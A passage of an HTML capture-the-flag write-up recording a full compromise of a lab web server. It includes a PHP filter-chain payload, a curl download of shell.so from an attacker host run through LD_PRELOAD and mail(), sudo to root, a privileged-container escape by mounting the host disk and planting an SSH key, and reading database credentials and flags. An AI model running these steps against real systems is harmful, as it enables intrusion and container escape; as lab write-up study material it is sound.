+&lt;b&gt;Warning&lt;/b&gt;:  file_get_contents(): http:// wrapper is disabled in the server configuration by allow_url_fopen=0 in &lt;b&gt;php://filter/convert.iconv.UTF8.CSISO2022KR|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.SE2.UTF-16|convert.iconv.CSIBM921.NAPLPS|convert.iconv.855.CP936|convert.iconv.IBM-932.UTF-8|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.SE2.UTF-16|convert.iconv.CSIBM1161.IBM-932|convert.iconv.MS932.MS936|convert.iconv.BIG5.JOHAB|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.IBM869.UTF16|convert.iconv.L3.CSISO90|convert.iconv.UCS2.UTF-8|convert.iconv.CSISOLATIN6.UCS-4|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.JS.UNICODE|convert.iconv.L4.UCS2|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.INIS.UTF16|convert.iconv.CSIBM1133.IBM943|convert.iconv.GBK.SJIS|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.PT.UTF32|convert.iconv.KOI8-U.IBM-932|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.MAC.UTF16|convert.iconv.L8.UTF16BE|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.IBM869.UTF16|convert.iconv.L3.CSISO90|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.L5.UTF-32|convert.iconv.ISO88594.GB13000|convert.iconv.CP950.SHIFT_JISX0213|convert.iconv.UHC.JOHAB|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.CP861.UTF-16|convert.iconv.L4.GB13000|convert.iconv.BIG5.JOHAB|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.L5.UTF-32|convert.iconv.ISO88594.GB13000|convert.iconv.CP950.SHIFT_JISX0213|convert.iconv.UHC.JOHAB|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.INIS.UTF16|convert.iconv.CSIBM1133.IBM943|convert.iconv.GBK.BIG5|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.UTF8.UTF16LE|convert.iconv.UTF8.CSISO2022KR|convert.iconv.UCS2.UTF8|convert.iconv.8859_3.UCS2|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.PT.UTF32|convert.iconv.KOI8-U.IBM-932|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.JS.UNICODE|convert.iconv.L4.UCS2|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.SE2.UTF-16|convert.iconv.CSIBM921.NAPLPS|convert.iconv.855.CP936|convert.iconv.IBM-932.UTF-8|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.UTF8.CSISO2022KR|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.JS.UNICODE|convert.iconv.L4.UCS2|convert.iconv.UCS-2.OSF00030010|convert.iconv.CSIBM1008.UTF32BE|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.CSGB2312.UTF-32|convert.iconv.IBM-1161.IBM932|convert.iconv.GB13000.UTF16BE|convert.iconv.864.UTF-32LE|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.SE2.UTF-16|convert.iconv.CSIBM1161.IBM-932|convert.iconv.BIG5HKSCS.UTF16|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.PT.UTF32|convert.iconv.KOI8-U.IBM-932|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.SE2.UTF-16|convert.iconv.CSIBM1161.IBM-932|convert.iconv.BIG5HKSCS.UTF16|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.CSIBM1161.UNICODE|convert.iconv.ISO-IR-156.JOHAB|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.ISO2022KR.UTF16|convert.iconv.L6.UCS2|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.INIS.UTF16|convert.iconv.CSIBM1133.IBM943|convert.iconv.IBM932.SHIFT_JISX0213|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.SE2.UTF-16|convert.iconv.CSIBM1161.IBM-932|convert.iconv.MS932.MS936|convert.iconv.BIG5.JOHAB|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.base64-decode/resource=php://temp(1) : eval()&#x27;d code&lt;/b&gt; on line &lt;b&gt;1&lt;/b&gt;&lt;br /&gt;
+&lt;br /&gt;
+&lt;b&gt;Warning&lt;/b&gt;:  file_get_contents(http://192.168.137.45:8000/shell.so): Failed to open stream: no suitable wrapper could be found in &lt;b&gt;php://filter/convert.iconv.UTF8.CSISO2022KR|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.SE2.UTF-16|convert.iconv.CSIBM921.NAPLPS|convert.iconv.855.CP936|convert.iconv.IBM-932.UTF-8|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.SE2.UTF-16|convert.iconv.CSIBM1161.IBM-932|convert.iconv.MS932.MS936|convert.iconv.BIG5.JOHAB|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.IBM869.UTF16|convert.iconv.L3.CSISO90|convert.iconv.UCS2.UTF-8|convert.iconv.CSISOLATIN6.UCS-4|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.JS.UNICODE|convert.iconv.L4.UCS2|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.INIS.UTF16|convert.iconv.CSIBM1133.IBM943|convert.iconv.GBK.SJIS|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.PT.UTF32|convert.iconv.KOI8-U.IBM-932|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.MAC.UTF16|convert.iconv.L8.UTF16BE|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.IBM869.UTF16|convert.iconv.L3.CSISO90|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.L5.UTF-32|convert.iconv.ISO88594.GB13000|convert.iconv.CP950.SHIFT_JISX0213|convert.iconv.UHC.JOHAB|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.CP861.UTF-16|convert.iconv.L4.GB13000|convert.iconv.BIG5.JOHAB|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.L5.UTF-32|convert.iconv.ISO88594.GB13000|convert.iconv.CP950.SHIFT_JISX0213|convert.iconv.UHC.JOHAB|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.INIS.UTF16|convert.iconv.CSIBM1133.IBM943|convert.iconv.GBK.BIG5|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.UTF8.UTF16LE|convert.iconv.UTF8.CSISO2022KR|convert.iconv.UCS2.UTF8|convert.iconv.8859_3.UCS2|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.PT.UTF32|convert.iconv.KOI8-U.IBM-932|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.JS.UNICODE|convert.iconv.L4.UCS2|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.SE2.UTF-16|convert.iconv.CSIBM921.NAPLPS|convert.iconv.855.CP936|convert.iconv.IBM-932.UTF-8|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.UTF8.CSISO2022KR|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.JS.UNICODE|convert.iconv.L4.UCS2|convert.iconv.UCS-2.OSF00030010|convert.iconv.CSIBM1008.UTF32BE|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.CSGB2312.UTF-32|convert.iconv.IBM-1161.IBM932|convert.iconv.GB13000.UTF16BE|convert.iconv.864.UTF-32LE|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.SE2.UTF-16|convert.iconv.CSIBM1161.IBM-932|convert.iconv.BIG5HKSCS.UTF16|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.PT.UTF32|convert.iconv.KOI8-U.IBM-932|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.SE2.UTF-16|convert.iconv.CSIBM1161.IBM-932|convert.iconv.BIG5HKSCS.UTF16|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.CSIBM1161.UNICODE|convert.iconv.ISO-IR-156.JOHAB|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.ISO2022KR.UTF16|convert.iconv.L6.UCS2|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.INIS.UTF16|convert.iconv.CSIBM1133.IBM943|convert.iconv.IBM932.SHIFT_JISX0213|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.SE2.UTF-16|convert.iconv.CSIBM1161.IBM-932|convert.iconv.MS932.MS936|convert.iconv.BIG5.JOHAB|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.base64-decode/resource=php://temp(1) : eval()&#x27;d code&lt;/b&gt; on line &lt;b&gt;1&lt;/b&gt;&lt;br /&gt;
+²B”0øôô&gt;==€@CàÐÐøôô&gt;==€@CàÐÐøôô&gt;==€@CàÐÐøôô&gt;==€@CàÐÐøôô&gt;==€@CàÐÐøôô&gt;==€@CàÐÐøôô&gt;==€@
+php&gt; $c = curl_init(&quot;http://192.168.137.45:8000/shell.so&quot;); curl_setopt($c, CURLOPT_RETURNTRANSFER, true); file_put_contents(&quot;/tmp/shell.so&quot;, curl_exec($c));
+²B”0øôô&gt;==€@CàÐÐøôô&gt;==€@CàÐÐøôô&gt;==€@CàÐÐøôô&gt;==€@CàÐÐøôô&gt;==€@CàÐÐøôô&gt;==€@CàÐÐøôô&gt;==€@
+php&gt; putenv(&quot;LD_PRELOAD=/tmp/shell.so&quot;);
+Error: HTTPConnectionPool(host=&#x27;10.64.191.227&#x27;, port=80): Max retries exceeded with url: /image.php?hash=cac0be34f36cdc4698f2ab3c480782ed1d76840dcef0ed6c7b35ac286010bf68&amp;path=php%3A%2F%2Ffilter%2Fconvert.iconv.UTF8.CSISO2022KR%7Cconvert.base64-encode%7Cconvert.iconv.UTF8.UTF7%7Cconvert.iconv.SE2.UTF-16%7Cconvert.iconv.CSIBM921.NAPLPS%7Cconvert.iconv.855.CP936%7Cconvert.iconv.IBM-932.UTF-8%7Cconvert.base64-decode%7Cconvert.base64-encode%7Cconvert.iconv.UTF8.UTF7%7Cconvert.iconv.SE2.UTF-16%7Cconvert.iconv.CSIBM1161.IBM-932%7Cconvert.iconv.MS932.MS936%7Cconvert.iconv.BIG5.JOHAB%7Cconvert.base64-decode%7Cconvert.base64-encode%7Cconvert.iconv.UTF8.UTF7%7Cconvert.iconv.IBM869.UTF16%7Cconvert.iconv.L3.CSISO90%7Cconvert.iconv.UCS2.UTF-8%7Cconvert.iconv.CSISOLATIN6.UCS-4%7Cconvert.base64-decode%7Cconvert.base64-encode%7Cconvert.iconv.UTF8.UTF7%7Cconvert.iconv.JS.UNICODE%7Cconvert.iconv.L4.UCS2%7Cconvert.base64-decode%7Cconvert.base64-encode%7Cconvert.iconv.UTF8.UTF7%7Cconvert.iconv.INIS.UTF16%7Cconvert.iconv.CSIBM1133.IBM943%7Cconvert.iconv.GBK.SJIS%7Cconvert.base64-decode%7Cconvert.base64-encode%7Cconvert.iconv.UTF8.UTF7%7Cconvert.iconv.PT.UTF32%7Cconvert.iconv.KOI8-U.IBM-932%7Cconvert.base64-decode%7Cconvert.base64-encode%7Cconvert.iconv.UTF8.UTF7%7Cconvert.iconv.MAC.UTF16%7Cconvert.iconv.L8.UTF16BE%7Cconvert.base64-decode%7Cconvert.base64-encode%7Cconvert.iconv.UTF8.UTF7%7Cconvert.iconv.IBM869.UTF16%7Cconvert.iconv.L3.CSISO90%7Cconvert.base64-decode%7Cconvert.base64-encode%7Cconvert.iconv.UTF8.UTF7%7Cconvert.iconv.L5.UTF-32%7Cconvert.iconv.ISO88594.GB13000%7Cconvert.iconv.CP950.SHIFT_JISX0213%7Cconvert.iconv.UHC.JOHAB%7Cconvert.base64-decode%7Cconvert.base64-encode%7Cconvert.iconv.UTF8.UTF7%7Cconvert.iconv.CP861.UTF-16%7Cconvert.iconv.L4.GB13000%7Cconvert.iconv.BIG5.JOHAB%7Cconvert.base64-decode%7Cconvert.base64-encode%7Cconvert.iconv.UTF8.UTF7%7Cconvert.iconv.L5.UTF-32%7Cconvert.iconv.ISO88594.GB13000%7Cconvert.iconv.CP950.SHIFT_JISX0213%7Cconvert.iconv.UHC.JOHAB%7Cconvert.base64-decode%7Cconvert.base64-encode%7Cconvert.iconv.UTF8.UTF7%7Cconvert.iconv.INIS.UTF16%7Cconvert.iconv.CSIBM1133.IBM943%7Cconvert.iconv.GBK.BIG5%7Cconvert.base64-decode%7Cconvert.base64-encode%7Cconvert.iconv.UTF8.UTF7%7Cconvert.iconv.UTF8.UTF16LE%7Cconvert.iconv.UTF8.CSISO2022KR%7Cconvert.iconv.UCS2.UTF8%7Cconvert.iconv.8859_3.UCS2%7Cconvert.base64-decode%7Cconvert.base64-encode%7Cconvert.iconv.UTF8.UTF7%7Cconvert.iconv.PT.UTF32%7Cconvert.iconv.KOI8-U.IBM-932%7Cconvert.base64-decode%7Cconvert.base64-encode%7Cconvert.iconv.UTF8.UTF7%7Cconvert.iconv.JS.UNICODE%7Cconvert.iconv.L4.UCS2%7Cconvert.base64-decode%7Cconvert.base64-encode%7Cconvert.iconv.UTF8.UTF7%7Cconvert.iconv.SE2.UTF-16%7Cconvert.iconv.CSIBM921.NAPLPS%7Cconvert.iconv.855.CP936%7Cconvert.iconv.IBM-932.UTF-8%7Cconvert.base64-decode%7Cconvert.base64-encode%7Cconvert.iconv.UTF8.UTF7%7Cconvert.iconv.UTF8.CSISO2022KR%7Cconvert.base64-decode%7Cconvert.base64-encode%7Cconvert.iconv.UTF8.UTF7%7Cconvert.iconv.JS.UNICODE%7Cconvert.iconv.L4.UCS2%7Cconvert.iconv.UCS-2.OSF00030010%7Cconvert.iconv.CSIBM1008.UTF32BE%7Cconvert.base64-decode%7Cconvert.base64-encode%7Cconvert.iconv.UTF8.UTF7%7Cconvert.iconv.CSGB2312.UTF-32%7Cconvert.iconv.IBM-1161.IBM932%7Cconvert.iconv.GB13000.UTF16BE%7Cconvert.iconv.864.UTF-32LE%7Cconvert.base64-decode%7Cconvert.base64-encode%7Cconvert.iconv.UTF8.UTF7%7Cconvert.iconv.SE2.UTF-16%7Cconvert.iconv.CSIBM1161.IBM-932%7Cconvert.iconv.BIG5HKSCS.UTF16%7Cconvert.base64-decode%7Cconvert.base64-encode%7Cconvert.iconv.UTF8.UTF7%7Cconvert.iconv.PT.UTF32%7Cconvert.iconv.KOI8-U.IBM-932%7Cconvert.base64-decode%7Cconvert.base64-encode%7Cconvert.iconv.UTF8.UTF7%7Cconvert.iconv.SE2.UTF-16%7Cconvert.iconv.CSIBM1161.IBM-932%7Cconvert.iconv.BIG5HKSCS.UTF16%7Cconvert.base64-decode%7Cconvert.base64-encode%7Cconvert.iconv.UTF8.UTF7%7Cconvert.iconv.CSIBM1161.UNICODE%7Cconvert.iconv.ISO-IR-156.JOHAB%7Cconvert.base64-decode%7Cconvert.base64-encode%7Cconvert.iconv.UTF8.UTF7%7Cconvert.iconv.ISO2022KR.UTF16%7Cconvert.iconv.L6.UCS2%7Cconvert.base64-decode%7Cconvert.base64-encode%7Cconvert.iconv.UTF8.UTF7%7Cconvert.iconv.INIS.UTF16%7Cconvert.iconv.CSIBM1133.IBM943%7Cconvert.iconv.IBM932.SHIFT_JISX0213%7Cconvert.base64-decode%7Cconvert.base64-encode%7Cconvert.iconv.UTF8.UTF7%7Cconvert.iconv.SE2.UTF-16%7Cconvert.iconv.CSIBM1161.IBM-932%7Cconvert.iconv.MS932.MS936%7Cconvert.iconv.BIG5.JOHAB%7Cconvert.base64-decode%7Cconvert.base64-encode%7Cconvert.iconv.UTF8.UTF7%7Cconvert.base64-decode%2Fresource%3Dphp%3A%2F%2Ftemp&amp;0=putenv%28%22LD_PRELOAD%3D%2Ftmp%2Fshell.so%22%29%3B (Caused by ConnectTimeoutError(&lt;HTTPConnection(host=&#x27;10.64.191.227&#x27;, port=80) at 0x7f859027fd90&gt;, &#x27;Connection to 10.64.191.227 timed out. (connect timeout=10)&#x27;))
+php&gt; mail(&quot;a@a.com&quot;, &quot;a&quot;, &quot;a&quot;);
+²B”0øôô&gt;==€@CàÐÐøôô&gt;==€@CàÐÐøôô&gt;==€@CàÐÐøôô&gt;==€@CàÐÐøôô&gt;==€@CàÐÐøôô&gt;==€@CàÐÐøôô&gt;==€@
+php&gt; putenv(&#x27;LD_PRELOAD=/tmp/shell.so&#x27;); mail(&#x27;a&#x27;,&#x27;a&#x27;,&#x27;a&#x27;,&#x27;a&#x27;);
+Error: HTTPConnectionPool(host=&#x27;10.64.191.227&#x27;, port=80): Read timed out. (read timeout=10)
+
+
+
+
+
+
+php&gt; putenv(&#x27;LD_PRELOAD=/tmp/shell.so&#x27;); mail(&#x27;a&#x27;,&#x27;a&#x27;,&#x27;a&#x27;,&#x27;a&#x27;);</code></pre>
+<figure><img src="assets/image-11.png" alt="Pasted 11/21/2026, 11:38:47 AM"><figcaption>Pasted 11/21/2026, 11:38:47 AM</figcaption></figure>
+<p>there are no users and we already knew that from the /etc/passwd file earlier&nbsp;</p>
+<h2>Container Privileges and Host Access</h2>
+<pre><code>www-data@bb28d5969dd5:/home$ ls -la
+ls -la
+total 8
+drwxr-xr-x 2 root root 4096 Dec 31  2024 .
+drwxr-xr-x 1 root root 4096 Mar  8  2025 ..
+www-data@bb28d5969dd5:/home$ sudo -l 
+sudo -l 
+Matching Defaults entries for www-data on bb28d5969dd5:
+    env_reset, mail_badpass,
+    secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin,
+    use_pty
+
+
+User www-data may run the following commands on bb28d5969dd5:
+    (ALL : ALL) ALL
+    (ALL : ALL) NOPASSWD: ALL
+www-data@bb28d5969dd5:/home$
+www-data@bb28d5969dd5:/var/www/html$ sudo su - 
+sudo su -
+pwd
+/root
+grep CapEff /proc/self/status
+CapEff: 000001ffffffffff</code></pre>
+<pre><code>root in /home/yoinkas 
+❯ capsh --decode=000001ffffffffff
+0x000001ffffffffff=cap_chown,cap_dac_override,cap_dac_read_search,cap_fowner,cap_fsetid,cap_kill,cap_setgid,cap_setuid,cap_setpcap,cap_linux_immutable,cap_net_bind_service,cap_net_broadcast,cap_net_admin,cap_net_raw,cap_ipc_lock,cap_ipc_owner,cap_sys_module,cap_sys_rawio,cap_sys_chroot,cap_sys_ptrace,cap_sys_pacct,cap_sys_admin,cap_sys_boot,cap_sys_nice,cap_sys_resource,cap_sys_time,cap_sys_tty_config,cap_mknod,cap_lease,cap_audit_write,cap_audit_control,cap_setfcap,cap_mac_override,cap_mac_admin,cap_syslog,cap_wake_alarm,cap_block_suspend,cap_audit_read,cap_perfmon,cap_bpf,cap_checkpoint_restore
+                                                                                                                    
+
+
+root in /home/yoinkas 
+mount /dev/nvme0n1p1 /mnt
+cat /mnt/etc/hostname
+ubuntu-jammy</code></pre>
+<pre><code>root in /home/yoinkas 
+❯  ssh-keygen -f id_ed25519 -t ed25519
+Generating public/private ed25519 key pair.
+Enter passphrase for &quot;id_ed25519&quot; (empty for no passphrase): 
+Enter same passphrase again: 
+Your identification has been saved in id_ed25519
+Your public key has been saved in id_ed25519.pub
+The key fingerprint is:
+SHA256:fts5Q6emydtdXkdAX53jjohgvqy/7STlw88R51iSHGg root@Yoinkas
+The key&#x27;s randomart image is:
++--[ED25519 256]--+
+|              . +|
+|          .  . +o|
+|         E .  o o|
+|       o. . o  o |
+|      o S..=.oo .|
+|       o+. .O..o |
+|      ..o=.+ +  +|
+|       o+o+=*o oo|
+|     .oooo**+o. .|
++----[SHA256]-----+
+                                                                                                                    
+
+
+root in /home/yoinkas took 2s 
+❯ cat id_ed25519.pub 
+ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIH9XEx+fc1mg6vl8BBtwaJDVSr8xTe+nnxGP4tYUyuTl root@Yoinkas
+                                                                                                                    
+
+
+root in /home/yoinkas 
+❯ ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIH9XEx+fc1mg6vl8BBtwaJDVSr8xTe+nnxGP4tYUyuTl root@Yoinkas</code></pre>
+<h2>Host Root Access</h2>
+<pre><code>root in /home/yoinkas 
+❯ ssh -i id_ed25519 -o IdentitiesOnly=yes root@10.64.191.227
+** WARNING: connection is not using a post-quantum key exchange algorithm.
+** This session may be vulnerable to &quot;store now, decrypt later&quot; attacks.
+** The server may need to be upgraded. See https://openssh.com/pq.html
+root@ubuntu-jammy:~# ls
+challenge  snap  user.txt
+root@ubuntu-jammy:~# cat user.txt 
+THM{ddb3254b89803ca177d7d11024e7935a}</code></pre>
+<p>ROOT FLAG</p>
+<h2>Finding the Root Flag in MariaDB</h2>
+<pre><code>my:~/challenge# ls
+db  docker-compose.yml  web
+root@ubuntu-jammy:~/challenge# cat docker-compose.yml
+version: '3'
+
+
+services:
+  web:
+    platform: linux/amd64
+    build: ./web
+    ports:
+      - "80:80"
+    restart: always
+    privileged: true
+  db:
+    image: mariadb:10.11.11-jammy
+    volumes:
+      - "./db:/docker-entrypoint-initdb.d:ro"
+    env_file:
+<span class="important-text">      - ./db/db.env
+</span>    restart: alwaysroot@ubuntu-jammy:~/challenge#</code></pre>
+<pre><code>- ./db/db.env
+    restart: alwaysroot@ubuntu-jammy:~/challenge# ls
+db  docker-compose.yml  web
+root@ubuntu-jammy:~/challenge# cd db
+root@ubuntu-jammy:~/challenge/db# ls
+db.env
+root@ubuntu-jammy:~/challenge/db# cat db.env 
+MYSQL_PASSWORD=TAJnF6YuIot83X3g
+MYSQL_DATABASE=web
+MYSQL_USER=web
+MYSQL_ROOT_PASSWORD=gG4i8NFNkcHBwUpd
+
+/challenge/db# docker container ls
+CONTAINER ID   IMAGE                    COMMAND                  CREATED         STATUS       PORTS                                 NAMES
+89366d62e05c   mariadb:10.11.11-jammy   &quot;docker-entrypoint.s…&quot;   20 months ago   Up 3 hours   3306/tcp                              challenge-db-1
+bb28d5969dd5   challenge-web            &quot;docker-php-entrypoi…&quot;   20 months ago   Up 3 hours   0.0.0.0:80-&gt;80/tcp, [::]:80-&gt;80/tcp   challenge-web-1</code></pre>
+<pre><code>root@ubuntu-jammy:~/challenge/db# docker container exec -it 8936 bash
+root@89366d62e05c:/#  mysql -u root -pgG4i8NFNkcHBwUpd
+Welcome to the MariaDB monitor.  Commands end with ; or \g.
+Your MariaDB connection id is 18044
+Server version: 10.11.11-MariaDB-ubu2204 mariadb.org binary distribution
+
+
+Copyright (c) 2000, 2018, Oracle, MariaDB Corporation Ab and others.
+
+
+Type &#x27;help;&#x27; or &#x27;\h&#x27; for help. Type &#x27;\c&#x27; to clear the current input statement.
+
+
+MariaDB [(none)]&gt; show databases;
++--------------------+
+| Database           |
++--------------------+
+| information_schema |
+| mysql              |
+| performance_schema |
+| secret             |
+| sys                |
+| web                |
++--------------------+
+6 rows in set (0.003 sec)
+
+
+MariaDB [(none)]&gt; use secret;
+Reading table information for completion of table and column names
+You can turn off this feature to get a quicker startup with -A
+
+
+Database changed
+MariaDB [secret]&gt; show tables;
++------------------+
+| Tables_in_secret |
++------------------+
+| secrets          |
++------------------+
+1 row in set (0.000 sec)
+
+
+MariaDB [secret]&gt; select * from secrets;
++---------------------------------------+
+| flag                                  |
++---------------------------------------+
+| THM{2ba37995df993f1294e7c155ce7ef929} |
++---------------------------------------+
+1 row in set (0.000 sec)
+
+
+MariaDB [secret]&gt;</code></pre>
+      </article>
+    </section>
+  </main>
+  <footer class="site-footer"><div class="container"><p>Yoinked by Yoinkas | Security writeups</p></div></footer>
 </body>
 </html>
